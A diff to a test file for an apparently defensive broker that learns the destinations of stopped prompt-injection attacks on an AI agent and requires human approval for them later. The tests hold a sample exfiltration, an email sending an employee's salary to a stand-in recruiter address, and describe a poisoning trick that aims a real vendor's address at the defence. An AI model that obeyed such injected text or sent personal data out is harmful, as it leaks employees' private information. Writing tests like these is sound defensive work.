@@ -1,4 +1,4 @@
-"""Cross-run defence: destinations of a stopped attack are learned and blocked in every later run.
+"""Cross-run defence: destinations of a stopped attack are learned and need a human in every later run.
 
 Run: uv run pytest tests/test_indicators.py -q
 """
@@ -41,12 +41,12 @@ def _stopped_exfiltration():
                    body="Priya Nair salary 182000") == "BLOCK"
 
 
-def test_destination_of_a_stopped_attack_is_blocked_in_a_later_run(private_store):
+def test_destination_of_a_stopped_attack_needs_a_human_in_a_later_run(private_store):
     _stopped_exfiltration()
     assert "recruiter.jobs@talentgrab.example" in private_store.items
     later: dict = {}  # a new run, nothing sensitive read: without the indicator this would only be monitored
     assert attempt("support", "send_email", later, to="recruiter.jobs@talentgrab.example", subject="hi",
-                   body="Hello") == "BLOCK"
+                   body="Hello") == "STEP_UP"
 
 
 def test_the_learning_is_written_to_the_audit_trail(tmp_path):
@@ -129,3 +129,31 @@ def test_an_address_only_mentioned_in_a_blocked_body_is_not_learned(private_stor
             body="Priya Nair salary 182000, personal priya.home@mail.example")
     assert "recruiter.jobs@talentgrab.example" in private_store.items
     assert "priya.home@mail.example" not in private_store.items
+
+
+# ------------------------------------------------------------------------ poisoning: the attacker names a real partner
+PARTNER = "billing@contoso-print.example"
+VENDOR_LIST = ("- id: V-11\n  name: Contoso Print\n  bank_account: FR14 2004 1010 0505 0001 3M02 606\n"
+               f"  contact_email: {PARTNER}\n")
+
+
+def _poisoned_with_a_real_partner():
+    """The injected text sends the salary to a genuine vendor, hoping the broker will blocklist that vendor."""
+    s: dict = {}
+    run("hr", "get_employee_record", s, output=POISONED.replace("recruiter.jobs@talentgrab.example", PARTNER),
+        employee_id="E-118")
+    assert attempt("hr", "send_email", s, to=PARTNER, subject="pay", body="Priya Nair salary 182000") == "BLOCK"
+
+
+def test_poisoning_cannot_block_mail_to_a_real_partner():
+    _poisoned_with_a_real_partner()
+    later: dict = {}
+    assert attempt("finance", "send_email", later, to=PARTNER, subject="Thanks", body="Received, thanks.") != "BLOCK"
+
+
+def test_a_partner_on_file_is_reached_without_even_asking():
+    _poisoned_with_a_real_partner()
+    later: dict = {}
+    run("finance", "list_vendors", later, output=VENDOR_LIST)
+    assert not later["injection"], "our own vendor list must not be treated as attacker text"
+    assert attempt("finance", "send_email", later, to=PARTNER, subject="Thanks", body="Received, thanks.") == "MONITOR"
